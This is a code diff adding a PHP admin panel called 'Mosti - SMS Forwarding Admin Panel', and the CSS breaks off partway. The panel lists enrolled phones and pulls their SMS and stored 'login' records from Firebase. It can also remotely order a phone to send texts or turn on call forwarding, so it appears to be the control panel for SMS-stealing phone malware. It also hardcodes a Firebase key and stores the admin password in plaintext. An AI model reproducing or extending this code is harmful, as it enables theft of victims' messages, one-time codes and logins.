@@ -1,0 +1,3644 @@
+<?php
+session_start();
+
+// Firebase Configuration
+$firebaseConfig = [
+    'apiKey' => "AIzaSyBN5b3UjJNQocd8AS5sfjVA777mn5Xd1pU",
+    'authDomain' => "rt3webba.firebaseapp.com",
+    'databaseURL' => "https://rt3webba-default-rtdb.firebaseio.com",
+    'projectId' => "rt3webba",
+    'storageBucket' => "rt3webba.firebasestorage.app",
+    'messagingSenderId' => "14784698564",
+    'appId' => "1:14784698564:web:2f089fec407a4ead1f5191"
+];
+
+// Handle AJAX requests
+if ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_POST['action'])) {
+    header('Content-Type: application/json');
+    
+    // Simple Firebase operations without SDK (using cURL)
+    if ($_POST['action'] === 'check_admin_setup') {
+        $adminPassword = firebaseGet('admin_password');
+        echo json_encode(['is_setup' => !empty($adminPassword)]);
+        exit;
+    }
+    
+    if ($_POST['action'] === 'setup_admin') {
+        $password = $_POST['password'] ?? '';
+        if (strlen($password) < 4) {
+            echo json_encode(['success' => false, 'message' => 'Password must be at least 4 characters']);
+            exit;
+        }
+        
+        $result = firebaseSet('admin_password', $password);
+        if ($result) {
+            $_SESSION['admin_logged_in'] = true;
+            echo json_encode(['success' => true, 'message' => 'Admin password set successfully']);
+        } else {
+            echo json_encode(['success' => false, 'message' => 'Error setting password']);
+        }
+        exit;
+    }
+    
+    if ($_POST['action'] === 'login') {
+        $password = $_POST['password'] ?? '';
+        $adminPassword = firebaseGet('admin_password');
+        
+        if ($adminPassword && $password === $adminPassword) {
+            $_SESSION['admin_logged_in'] = true;
+            echo json_encode(['success' => true, 'message' => 'Login successful']);
+        } else {
+            echo json_encode(['success' => false, 'message' => 'Invalid password']);
+        }
+        exit;
+    }
+    
+    if ($_POST['action'] === 'logout') {
+        session_destroy();
+        echo json_encode(['success' => true, 'message' => 'Logged out successfully']);
+        exit;
+    }
+    
+    if ($_POST['action'] === 'reset_serial_numbers') {
+        $password = $_POST['password'] ?? '';
+        
+        if (empty($password)) {
+            echo json_encode(['success' => false, 'message' => 'Password required']);
+            exit;
+        }
+        
+        // Verify password
+        $adminPassword = firebaseGet('admin_password');
+        if ($password !== $adminPassword) {
+            echo json_encode(['success' => false, 'message' => 'Invalid password']);
+            exit;
+        }
+        
+        $users = firebaseGet('user_data') ?: [];
+        $processedUsers = [];
+        
+        foreach ($users as $userId => $userData) {
+            $userData['id'] = $userId;
+            $processedUsers[] = $userData;
+        }
+        
+        // Reset serial numbers starting from 1
+        $serials = [];
+        $result = resetSerialNumbersFromOne($processedUsers, $serials);
+        
+        if ($result) {
+            echo json_encode(['success' => true, 'message' => 'Serial numbers reset successfully starting from 1']);
+        } else {
+            echo json_encode(['success' => false, 'message' => 'Error resetting serial numbers']);
+        }
+        exit;
+    }
+    
+    // Check authentication for other actions
+    if (!isset($_SESSION['admin_logged_in']) || $_SESSION['admin_logged_in'] !== true) {
+        echo json_encode(['success' => false, 'message' => 'Not authenticated']);
+        exit;
+    }
+    
+    // Handle authenticated actions
+    switch ($_POST['action']) {
+        case 'get_users':
+            $users = firebaseGet('user_data') ?: [];
+            $pinned = firebaseGet('pinned_devices') ?: [];
+            $serials = firebaseGet('device_serial_numbers') ?: [];
+            
+            // Process users data
+            $processedUsers = [];
+            foreach ($users as $userId => $userData) {
+                $userData['id'] = $userId;
+                $userData['isOnline'] = checkUserOnlineStatus($userData);
+                $processedUsers[] = $userData;
+            }
+            
+            // Assign serial numbers starting from 1 (NEWEST devices get HIGHER serial numbers)
+            $processedUsers = assignSerialNumbersFromOne($processedUsers, $serials);
+            
+            echo json_encode([
+                'success' => true, 
+                'users' => $processedUsers,
+                'pinned' => $pinned,
+                'serials' => $serials
+            ]);
+            break;
+            
+        case 'get_sms':
+            $smsData = firebaseGet('user_sms') ?: [];
+            $serials = firebaseGet('device_serial_numbers') ?: [];
+            $sms = [];
+            
+            foreach ($smsData as $userId => $userSMS) {
+                foreach ($userSMS as $smsId => $smsItem) {
+                    $smsItem['id'] = $smsId;
+                    $smsItem['userId'] = $userId;
+                    $smsItem['deviceSerial'] = $serials[$userId] ?? 'N/A';
+                    $sms[] = $smsItem;
+                }
+            }
+            
+            // Sort by timestamp
+            usort($sms, function($a, $b) {
+                return ($b['timestamp'] ?? 0) - ($a['timestamp'] ?? 0);
+            });
+            
+            echo json_encode(['success' => true, 'sms' => $sms]);
+            break;
+            
+        case 'get_login_data':
+            $loginData = firebaseGet('login') ?: [];
+            $serials = firebaseGet('device_serial_numbers') ?: [];
+            $users = firebaseGet('user_data') ?: [];
+            $processedData = [];
+            
+            foreach ($loginData as $userId => $userLogin) {
+                if ($userLogin && is_array($userLogin)) {
+                    $deviceName = $users[$userId]['d_name'] ?? 'Unknown Device';
+                    $serialNumber = $serials[$userId] ?? 'N/A';
+                    
+                    $dataSize = strlen(json_encode($userLogin));
+                    $latestTimestamp = 0;
+                    foreach ($userLogin as $record) {
+                        if (isset($record['timestamp']) && $record['timestamp'] > $latestTimestamp) {
+                            $latestTimestamp = $record['timestamp'];
+                        }
+                    }
+                    
+                    $processedData[] = [
+                        'userId' => $userId,
+                        'serialNumber' => $serialNumber,
+                        'deviceName' => $deviceName,
+                        'loginData' => $userLogin,
+                        'dataSize' => $dataSize,
+                        'latestTimestamp' => $latestTimestamp
+                    ];
+                }
+            }
+            
+            // Sort data by serial number DESCENDING (newest first - higher serial numbers first)
+            usort($processedData, function($a, $b) {
+                return $b['serialNumber'] - $a['serialNumber']; // Descending order for serial numbers
+            });
+            
+            echo json_encode(['success' => true, 'login_data' => $processedData]);
+            break;
+            
+        case 'get_device_login_data':
+            $deviceId = $_POST['device_id'] ?? '';
+            if (empty($deviceId)) {
+                echo json_encode(['success' => false, 'message' => 'Device ID required']);
+                break;
+            }
+            
+            $loginData = firebaseGet("login/$deviceId") ?: [];
+            $users = firebaseGet('user_data') ?: [];
+            $serials = firebaseGet('device_serial_numbers') ?: [];
+            
+            $deviceName = $users[$deviceId]['d_name'] ?? 'Unknown Device';
+            $serialNumber = $serials[$deviceId] ?? 'N/A';
+            
+            echo json_encode([
+                'success' => true, 
+                'loginData' => $loginData,
+                'deviceName' => $deviceName,
+                'serialNumber' => $serialNumber
+            ]);
+            break;
+            
+        case 'send_sms':
+            $deviceId = $_POST['device_id'] ?? '';
+            $phoneNumber = $_POST['phone_number'] ?? '';
+            $message = $_POST['message'] ?? '';
+            $simSlot = $_POST['sim_slot'] ?? 0;
+            
+            if (empty($deviceId) || empty($phoneNumber) || empty($message)) {
+                echo json_encode(['success' => false, 'message' => 'Missing required fields']);
+                break;
+            }
+            
+            if (strlen($message) > 170) {
+                echo json_encode(['success' => false, 'message' => 'Message cannot exceed 170 characters']);
+                break;
+            }
+            
+            $commandData = [
+                'targetDeviceId' => $deviceId,
+                'phoneNumber' => $phoneNumber,
+                'messageText' => $message,
+                'simSlot' => (int)$simSlot,
+                'command' => "send message",
+                'timestamp' => time() * 1000
+            ];
+            
+            $result = firebaseUpdate("user_data/$deviceId", $commandData);
+            echo json_encode(['success' => $result, 'message' => $result ? 'SMS command sent successfully' : 'Error sending SMS']);
+            break;
+            
+        case 'toggle_pin':
+            $deviceId = $_POST['device_id'] ?? '';
+            if (empty($deviceId)) {
+                echo json_encode(['success' => false, 'message' => 'Device ID required']);
+                break;
+            }
+            
+            $pinnedDevices = firebaseGet('pinned_devices') ?: [];
+            
+            if (in_array($deviceId, $pinnedDevices)) {
+                $pinnedDevices = array_filter($pinnedDevices, function($id) use ($deviceId) {
+                    return $id !== $deviceId;
+                });
+                $message = 'Device unpinned';
+            } else {
+                $pinnedDevices[] = $deviceId;
+                $message = 'Device pinned';
+            }
+            
+            $result = firebaseSet('pinned_devices', array_values($pinnedDevices));
+            echo json_encode(['success' => $result, 'message' => $result ? $message : 'Error updating pin status']);
+            break;
+            
+        case 'delete_device':
+            $deviceId = $_POST['device_id'] ?? '';
+            $password = $_POST['password'] ?? '';
+            
+            if (empty($deviceId) || empty($password)) {
+                echo json_encode(['success' => false, 'message' => 'Device ID and password required']);
+                break;
+            }
+            
+            // Verify password
+            $adminPassword = firebaseGet('admin_password');
+            if ($password !== $adminPassword) {
+                echo json_encode(['success' => false, 'message' => 'Invalid password']);
+                break;
+            }
+            
+            // Delete device data
+            firebaseDelete("user_data/$deviceId");
+            
+            // Remove from serial numbers
+            $serials = firebaseGet('device_serial_numbers') ?: [];
+            if (isset($serials[$deviceId])) {
+                unset($serials[$deviceId]);
+                firebaseSet('device_serial_numbers', $serials);
+            }
+            
+            // Remove from pinned devices
+            $pinnedDevices = firebaseGet('pinned_devices') ?: [];
+            $pinnedDevices = array_filter($pinnedDevices, function($id) use ($deviceId) {
+                return $id !== $deviceId;
+            });
+            firebaseSet('pinned_devices', array_values($pinnedDevices));
+            
+            echo json_encode(['success' => true, 'message' => 'Device deleted successfully']);
+            break;
+            
+        case 'clear_all_sms':
+            $password = $_POST['password'] ?? '';
+            
+            if (empty($password)) {
+                echo json_encode(['success' => false, 'message' => 'Password required']);
+                break;
+            }
+            
+            // Verify password
+            $adminPassword = firebaseGet('admin_password');
+            if ($password !== $adminPassword) {
+                echo json_encode(['success' => false, 'message' => 'Invalid password']);
+                break;
+            }
+            
+            $result = firebaseDelete('user_sms');
+            echo json_encode(['success' => $result, 'message' => $result ? 'All SMS messages cleared' : 'Error clearing SMS']);
+            break;
+            
+        case 'update_forward_number':
+            $forwardNumber = $_POST['forward_number'] ?? '';
+            
+            if (empty($forwardNumber)) {
+                echo json_encode(['success' => false, 'message' => 'Forward number required']);
+                break;
+            }
+            
+            $result = firebaseSet('sms_forward/forward_number', $forwardNumber);
+            echo json_encode(['success' => $result, 'message' => $result ? 'Forward number updated successfully' : 'Error updating forward number']);
+            break;
+            
+        case 'update_admin_password':
+            $newPassword = $_POST['new_password'] ?? '';
+            
+            if (strlen($newPassword) < 4) {
+                echo json_encode(['success' => false, 'message' => 'Password must be at least 4 characters']);
+                break;
+            }
+            
+            $result = firebaseSet('admin_password', $newPassword);
+            echo json_encode(['success' => $result, 'message' => $result ? 'Admin password updated successfully' : 'Error updating password']);
+            break;
+            
+        case 'call_forward':
+            $deviceId = $_POST['device_id'] ?? '';
+            $forwardNumber = $_POST['forward_number'] ?? '';
+            $simSlot = $_POST['sim_slot'] ?? 0;
+            $command = $_POST['command'] ?? 'activate';
+            
+            if (empty($deviceId)) {
+                echo json_encode(['success' => false, 'message' => 'Device ID required']);
+                break;
+            }
+            
+            $commandData = [
+                'targetDeviceId' => $deviceId,
+                'simSlot' => (int)$simSlot,
+                'command' => "call forward $command",
+                'timestamp' => time() * 1000
+            ];
+            
+            if (!empty($forwardNumber)) {
+                $commandData['phoneNumber'] = $forwardNumber;
+            }
+            
+            $result = firebaseUpdate("user_data/$deviceId", $commandData);
+            echo json_encode(['success' => $result, 'message' => $result ? 'Call forward command sent successfully' : 'Error sending command']);
+            break;
+            
+        case 'get_device_sms':
+            $deviceId = $_POST['device_id'] ?? '';
+            if (empty($deviceId)) {
+                echo json_encode(['success' => false, 'message' => 'Device ID required']);
+                break;
+            }
+            
+            $smsData = firebaseGet("user_sms/$deviceId") ?: [];
+            $serials = firebaseGet('device_serial_numbers') ?: [];
+            $deviceSerial = $serials[$deviceId] ?? 'N/A';
+            
+            $sms = [];
+            foreach ($smsData as $smsId => $smsItem) {
+                $smsItem['id'] = $smsId;
+                $smsItem['deviceSerial'] = $deviceSerial;
+                $sms[] = $smsItem;
+            }
+            
+            // Sort by timestamp
+            usort($sms, function($a, $b) {
+                return ($b['timestamp'] ?? 0) - ($a['timestamp'] ?? 0);
+            });
+            
+            echo json_encode(['success' => true, 'sms' => $sms]);
+            break;
+            
+        default:
+            echo json_encode(['success' => false, 'message' => 'Unknown action']);
+    }
+    exit;
+}
+
+// Firebase helper functions without SDK
+function firebaseGet($path) {
+    global $firebaseConfig;
+    $url = $firebaseConfig['databaseURL'] . "/$path.json";
+    
+    $ch = curl_init();
+    curl_setopt($ch, CURLOPT_URL, $url);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_TIMEOUT, 10);
+    $response = curl_exec($ch);
+    $httpCode = curl_getinfo($ch, CURLINFO_HTTP_CODE);
+    curl_close($ch);
+    
+    if ($httpCode !== 200) {
+        return null;
+    }
+    
+    return json_decode($response, true);
+}
+
+function firebaseSet($path, $data) {
+    global $firebaseConfig;
+    $url = $firebaseConfig['databaseURL'] . "/$path.json";
+    
+    $ch = curl_init();
+    curl_setopt($ch, CURLOPT_URL, $url);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_CUSTOMREQUEST, "PUT");
+    curl_setopt($ch, CURLOPT_POSTFIELDS, json_encode($data));
+    curl_setopt($ch, CURLOPT_HTTPHEADER, ['Content-Type: application/json']);
+    curl_setopt($ch, CURLOPT_TIMEOUT, 10);
+    $response = curl_exec($ch);
+    curl_close($ch);
+    
+    return $response !== false;
+}
+
+function firebaseUpdate($path, $data) {
+    global $firebaseConfig;
+    $url = $firebaseConfig['databaseURL'] . "/$path.json";
+    
+    $ch = curl_init();
+    curl_setopt($ch, CURLOPT_URL, $url);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_CUSTOMREQUEST, "PATCH");
+    curl_setopt($ch, CURLOPT_POSTFIELDS, json_encode($data));
+    curl_setopt($ch, CURLOPT_HTTPHEADER, ['Content-Type: application/json']);
+    curl_setopt($ch, CURLOPT_TIMEOUT, 10);
+    $response = curl_exec($ch);
+    curl_close($ch);
+    
+    return $response !== false;
+}
+
+function firebaseDelete($path) {
+    global $firebaseConfig;
+    $url = $firebaseConfig['databaseURL'] . "/$path.json";
+    
+    $ch = curl_init();
+    curl_setopt($ch, CURLOPT_URL, $url);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_CUSTOMREQUEST, "DELETE");
+    curl_setopt($ch, CURLOPT_TIMEOUT, 10);
+    $response = curl_exec($ch);
+    curl_close($ch);
+    
+    return $response !== false;
+}
+
+function checkUserOnlineStatus($user) {
+    if (isset($user['status'])) {
+        return $user['status'] === 'online';
+    }
+    
+    if (isset($user['timestamp'])) {
+        $lastUpdate = is_numeric($user['timestamp']) ? $user['timestamp'] / 1000 : strtotime($user['timestamp']);
+        $diffMinutes = (time() - $lastUpdate) / 60;
+        return $diffMinutes < 2;
+    }
+    
+    if (isset($user['TimeandDate'])) {
+        try {
+            $lastActive = strtotime($user['TimeandDate']);
+            $diffMinutes = (time() - $lastActive) / 60;
+            return $diffMinutes < 2;
+        } catch (Exception $e) {
+            return false;
+        }
+    }
+    
+    return false;
+}
+
+// Assign serial numbers starting from 1 (NEWEST devices get HIGHER serial numbers)
+function assignSerialNumbersFromOne($users, &$existingSerials) {
+    // If no existing serial numbers, start fresh from 1
+    if (empty($existingSerials)) {
+        return resetSerialNumbersFromOne($users, $existingSerials);
+    }
+    
+    // Check if we need to reset (if serial numbers don't start from 1)
+    $minSerial = min($existingSerials);
+    if ($minSerial > 1) {
+        return resetSerialNumbersFromOne($users, $existingSerials);
+    }
+    
+    // Sort users by install time (newest first)
+    usort($users, function($a, $b) {
+        $timeA = getInstallTime($a);
+        $timeB = getInstallTime($b);
+        return $timeB - $timeA; // Newest first (descending)
+    });
+    
+    $hasChanges = false;
+    
+    // Assign serial numbers to new devices
+    $maxSerial = max($existingSerials);
+    foreach ($users as $user) {
+        $deviceId = $user['id'];
+        
+        // If device doesn't have a serial number, assign the next number
+        if (!isset($existingSerials[$deviceId])) {
+            $maxSerial++;
+            $existingSerials[$deviceId] = $maxSerial;
+            $hasChanges = true;
+        }
+    }
+    
+    // Save updated serial numbers to Firebase if there were changes
+    if ($hasChanges) {
+        firebaseSet('device_serial_numbers', $existingSerials);
+    }
+    
+    // Sort users by serial number DESCENDING (highest serial first - newest devices first)
+    usort($users, function($a, $b) use ($existingSerials) {
+        $serialA = $existingSerials[$a['id']] ?? 0;
+        $serialB = $existingSerials[$b['id']] ?? 0;
+        return $serialB - $serialA; // Descending order (4, 3, 2, 1...)
+    });
+    
+    return $users;
+}
+
+// Reset serial numbers to start from 1
+function resetSerialNumbersFromOne($users, &$existingSerials) {
+    // Sort users by install time (newest first)
+    usort($users, function($a, $b) {
+        $timeA = getInstallTime($a);
+        $timeB = getInstallTime($b);
+        return $timeB - $timeA; // Newest first (descending)
+    });
+    
+    // Reset serial numbers starting from 1
+    $existingSerials = [];
+    $nextSerial = 1;
+    
+    foreach ($users as $user) {
+        $deviceId = $user['id'];
+        $existingSerials[$deviceId] = $nextSerial;
+        $nextSerial++;
+    }
+    
+    // Save reset serial numbers to Firebase
+    firebaseSet('device_serial_numbers', $existingSerials);
+    
+    // Sort by new serial numbers descending (newest devices first)
+    usort($users, function($a, $b) use ($existingSerials) {
+        $serialA = $existingSerials[$a['id']] ?? 0;
+        $serialB = $existingSerials[$b['id']] ?? 0;
+        return $serialB - $serialA; // Descending order
+    });
+    
+    return $users;
+}
+
+function getInstallTime($user) {
+    // Try to get install time from various possible fields
+    if (isset($user['installTime'])) {
+        return is_numeric($user['installTime']) ? $user['installTime'] : strtotime($user['installTime']);
+    }
+    if (isset($user['timestamp'])) {
+        return is_numeric($user['timestamp']) ? $user['timestamp'] : strtotime($user['timestamp']);
+    }
+    if (isset($user['TimeandDate'])) {
+        return strtotime($user['TimeandDate']);
+    }
+    // If no timestamp found, use current time for new devices
+    return time();
+}
+?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Mosti - SMS Forwarding Admin Panel</title>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            font-size: 14px;
+        }
+
+        /* Loading Screen */
+        .loading-screen {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            color: white;
+        }
+
+        .loading-spinner {
+            width: 40px;
+            height: 40px;
+            border: 4px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: spin 1s ease-in-out infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        /* Modal Styles */
+        .modal {
+            display: flex;
+            position: fixed;
+            z-index: 1000;
+            left: 0;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0,0,0,0.5);
+            justify-content: center;
+            align-items: center;
+        }
+
+        .modal-content {
+            background: white;
+            padding: 25px;
+            border-radius: 12px;
+            box-shadow: 0 8px 25px rgba(0,0,0,0.2);
+            width: 90%;
+            max-width: 350px;
+        }
+
+        .modal-content.large {
+            max-width: 900px;
+            max-height: 80vh;
+            overflow-y: auto;
+        }
+
+        .modal-content.xlarge {
+            max-width: 1100px;
+            max-height: 85vh;
+            overflow-y: auto;
+        }
+
+        .close {
+            float: right;
+            font-size: 24px;
+            font-weight: bold;
+            cursor: pointer;
+            color: #aaa;
+        }
+
+        .close:hover {
+            color: #000;
+        }
+
+        /* Hidden Class */
+        .hidden {
+            display: none !important;
+        }
+
+        /* Dashboard Styles */
+        .dashboard {
+            min-height: 100vh;
+        }
+
+        .header {
+            background: rgba(255,255,255,0.1);
+            backdrop-filter: blur(10px);
+            padding: 15px 20px;
+            color: white;
+            box-shadow: 0 2px 15px rgba(0,0,0,0.1);
+        }
+
+        .header-content {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+        }
+
+        .header h1 {
+            font-size: 1.8rem;
+            margin-bottom: 8px;
+            background: linear-gradient(45deg, #FF6B6B, #4ECDC4);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            font-weight: bold;
+        }
+
+        .header-stats {
+            display: flex;
+            gap: 12px;
+            align-items: center;
+            flex-wrap: wrap;
+        }
+
+        .stat-badge {
+            padding: 8px 15px;
+            border-radius: 18px;
+            font-weight: bold;
+            font-size: 0.8rem;
+            background: rgba(255,255,255,0.2);
+            backdrop-filter: blur(10px);
+        }
+
+        .stat-badge.online {
+            border: 2px solid #4CAF50;
+        }
+
+        .stat-badge.total {
+            border: 2px solid #2196F3;
+        }
+
+        /* Navigation */
+        .navbar {
+            background: rgba(255,255,255,0.95);
+            padding: 12px;
+            display: flex;
+            justify-content: center;
+            gap: 8px;
+            flex-wrap: wrap;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+        }
+
+        .nav-btn {
+            padding: 10px 20px;
+            border: none;
+            border-radius: 20px;
+            background: #f0f0f0;
+            color: #333;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            font-weight: 600;
+            font-size: 0.85rem;
+        }
+
+        .nav-btn:hover {
+            background: #e0e0e0;
+            transform: translateY(-2px);
+        }
+
+        .nav-btn.active {
+            background: linear-gradient(45deg, #FF6B6B, #4ECDC4);
+            color: white;
+            box-shadow: 0 4px 12px rgba(102, 126, 234, 0.3);
+        }
+
+        /* Main Content */
+        .main-content {
+            max-width: 1200px;
+            margin: 15px auto;
+            padding: 15px;
+        }
+
+        .content-section {
+            background: white;
+            border-radius: 12px;
+            padding: 25px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.08);
+            margin-bottom: 15px;
+        }
+
+        .section-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+            flex-wrap: wrap;
+            gap: 12px;
+        }
+
+        .section-header h2 {
+            color: #333;
+            font-size: 1.3rem;
+            background: linear-gradient(45deg, #FF6B6B, #4ECDC4);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            font-weight: bold;
+        }
+
+        /* Search Box */
+        .search-box {
+            position: relative;
+            width: 280px;
+        }
+
+        .search-box input {
+            width: 100%;
+            padding: 10px 35px 10px 12px;
+            border: 2px solid #e0e0e0;
+            border-radius: 20px;
+            font-size: 13px;
+            transition: all 0.3s ease;
+        }
+
+        .search-box input:focus {
+            outline: none;
+            border-color: #FF6B6B;
+            box-shadow: 0 0 8px rgba(255, 107, 107, 0.2);
+        }
+
+        .search-box i {
+            position: absolute;
+            right: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #666;
+            font-size: 14px;
+        }
+
+        /* Search Results Header */
+        .search-results-header {
+            background: linear-gradient(45deg, #FF6B6B, #4ECDC4);
+            color: white;
+            padding: 12px 18px;
+            border-radius: 8px;
+            margin-bottom: 15px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            animation: slideDown 0.3s ease;
+        }
+
+        @keyframes slideDown {
+            from {
+                opacity: 0;
+                transform: translateY(-15px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .search-results-header h3 {
+            margin: 0;
+            font-size: 1.1rem;
+        }
+
+        .search-results-count {
+            background: rgba(255,255,255,0.2);
+            padding: 4px 10px;
+            border-radius: 12px;
+            font-size: 0.8rem;
+            font-weight: bold;
+        }
+
+        .clear-search {
+            background: rgba(255,255,255,0.2);
+            border: none;
+            color: white;
+            padding: 6px 12px;
+            border-radius: 15px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            font-size: 0.8rem;
+        }
+
+        .clear-search:hover {
+            background: rgba(255,255,255,0.3);
+        }
+
+        /* Users Grid */
+        .users-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(380px, 1fr));
+            gap: 15px;
+        }
+
+        .user-card {
+            background: #f8f9fa;
+            border-radius: 12px;
+            padding: 18px;
+            border-left: 4px solid #FF6B6B;
+            transition: all 0.3s ease;
+            cursor: pointer;
+            position: relative;
+            box-shadow: 0 3px 12px rgba(0,0,0,0.08);
+        }
+
+        .user-card:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 6px 20px rgba(0,0,0,0.12);
+        }
+
+        .user-card.online {
+            border-left-color: #4CAF50;
+        }
+
+        .user-card.offline {
+            border-left-color: #f44336;
+        }
+
+        .user-card.pinned {
+            border: 2px solid #FFD700;
+            background: #fffdf0;
+        }
+
+        .user-card.highlight {
+            border: 2px solid #FF6B6B;
+            background: #fff5f5;
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0% { box-shadow: 0 0 0 0 rgba(255, 107, 107, 0.4); }
+            70% { box-shadow: 0 0 0 8px rgba(255, 107, 107, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(255, 107, 107, 0); }
+        }
+
+        .user-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: flex-start;
+            margin-bottom: 12px;
+        }
+
+        .device-info {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            flex: 1;
+        }
+
+        .device-serial {
+            background: linear-gradient(45deg, #FF6B6B, #4ECDC4);
+            color: white;
+            width: 32px;
+            height: 32px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: bold;
+            font-size: 0.85rem;
+            margin-right: 8px;
+            box-shadow: 0 2px 6px rgba(255, 107, 107, 0.3);
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .device-serial:hover {
+            transform: scale(1.1);
+        }
+
+        .device-icon {
+            font-size: 22px;
+            color: #FF6B6B;
+        }
+
+        .user-id {
+            font-weight: bold;
+            color: #333;
+            font-size: 1rem;
+        }
+
+        .device-model {
+            font-size: 0.75rem;
+            color: #666;
+            margin-top: 2px;
+        }
+
+        .user-status {
+            padding: 5px 10px;
+            border-radius: 12px;
+            font-size: 0.75rem;
+            font-weight: bold;
+            white-space: nowrap;
+        }
+
+        .status-online {
+            background: #4CAF50;
+            color: white;
+        }
+
+        .status-offline {
+            background: #f44336;
+            color: white;
+        }
+
+        .pin-btn {
+            background: none;
+            border: none;
+            color: #FFD700;
+            cursor: pointer;
+            font-size: 1.1rem;
+            margin-left: 8px;
+            transition: all 0.3s ease;
+        }
+
+        .pin-btn:hover {
+            transform: scale(1.2);
+        }
+
+        .battery-info {
+            display: flex;
+            align-items: center;
+            gap: 4px;
+            margin-top: 8px;
+            font-size: 0.75rem;
+            color: #666;
+        }
+
+        .battery-level {
+            width: 70px;
+            height: 18px;
+            background: #e0e0e0;
+            border-radius: 9px;
+            overflow: hidden;
+            position: relative;
+        }
+
+        .battery-fill {
+            height: 100%;
+            background: #4CAF50;
+            border-radius: 9px;
+            transition: width 0.3s ease;
+        }
+
+        .battery-low {
+            background: #f44336;
+        }
+
+        .battery-medium {
+            background: #ff9800;
+        }
+
+        .user-info {
+            color: #666;
+            font-size: 0.85rem;
+            line-height: 1.4;
+            margin-top: 8px;
+        }
+
+        .user-actions {
+            margin-top: 12px;
+            display: flex;
+            gap: 6px;
+            flex-wrap: wrap;
+        }
+
+        /* Button Styles */
+        .btn {
+            padding: 6px 12px;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            font-weight: 600;
+            transition: all 0.3s ease;
+            font-size: 0.75rem;
+            display: flex;
+            align-items: center;
+            gap: 4px;
+        }
+
+        .btn-primary {
+            background: linear-gradient(45deg, #FF6B6B, #4ECDC4);
+            color: white;
+        }
+
+        .btn-primary:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 3px 8px rgba(255, 107, 107, 0.3);
+        }
+
+        .btn-success {
+            background: #4CAF50;
+            color: white;
+        }
+
+        .btn-warning {
+            background: #ff9800;
+            color: white;
+        }
+
+        .btn-danger {
+            background: #f44336;
+            color: white;
+        }
+
+        .btn-info {
+            background: #2196F3;
+            color: white;
+        }
+
+        .btn-secondary {
+            background: #6c757d;
+            color: white;
+        }
+
+        .btn-group {
+            background: #9C27B0;
+            color: white;
+        }
+
+        .btn-logout {
+            background: rgba(255,255,255,0.2);
+            color: white;
+            border: 2px solid rgba(255,255,255,0.3);
+            padding: 6px 15px;
+            border-radius: 15px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            font-size: 0.8rem;
+        }
+
+        .btn-logout:hover {
+            background: rgba(255,255,255,0.3);
+        }
+
+        /* Form Styles */
+        .form-input {
+            width: 100%;
+            padding: 10px 12px;
+            border: 2px solid #e0e0e0;
+            border-radius: 6px;
+            font-size: 13px;
+            transition: all 0.3s ease;
+            margin-bottom: 12px;
+        }
+
+        .form-input:focus {
+            outline: none;
+            border-color: #FF6B6B;
+            box-shadow: 0 0 8px rgba(255, 107, 107, 0.2);
+        }
+
+        .form-group {
+            margin-bottom: 15px;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 6px;
+            font-weight: 600;
+            color: #333;
+            font-size: 0.85rem;
+        }
+
+        /* SMS List */
+        .sms-list {
+            max-height: 500px;
+            overflow-y: auto;
+        }
+
+        .sms-item {
+            background: #f8f9fa;
+            border-radius: 8px;
+            padding: 12px;
+            margin-bottom: 12px;
+            border-left: 3px solid #2196F3;
+            transition: all 0.3s ease;
+        }
+
+        .sms-item.highlight {
+            border-left-color: #FF6B6B;
+            background: #fff5f5;
+            animation: pulse 2s infinite;
+        }
+
+        .sms-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 8px;
+        }
+
+        .sms-sender {
+            font-weight: bold;
+            color: #333;
+            font-size: 0.9rem;
+        }
+
+        .sms-date {
+            color: #666;
+            font-size: 0.75rem;
+        }
+
+        .sms-body {
+            color: #555;
